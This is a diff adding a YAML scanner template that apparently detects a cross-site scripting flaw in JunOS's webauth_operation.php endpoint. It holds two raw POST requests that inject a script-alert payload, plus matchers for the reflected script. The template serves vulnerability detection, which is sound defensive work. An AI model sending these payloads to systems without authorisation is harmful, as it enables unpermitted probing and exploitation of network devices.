@@ -1,0 +1,44 @@
+id: junos-xss
+info:
+  name: JunOS - Cross-Site Scripting
+  severity: medium
+  tags:
+  - junos
+  - xss
+  - vuln
+requests:
+- raw:
+  - 'POST /webauth_operation.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    rs=emit_debug_note&rsargs[]={{string}}&rsargs[]=<script>alert(''document.domain'');</script>
+
+    '
+  - 'POST /webauth_operation.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    rs=sajax_show_one_stub&rsargs[]={{string}}<script>alert(''document.domain'');</script>
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - 'ERROR: <script>alert(''document.domain'');</script>'
+    - monospace
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert('document.domain');</script>
+    - wrapper for
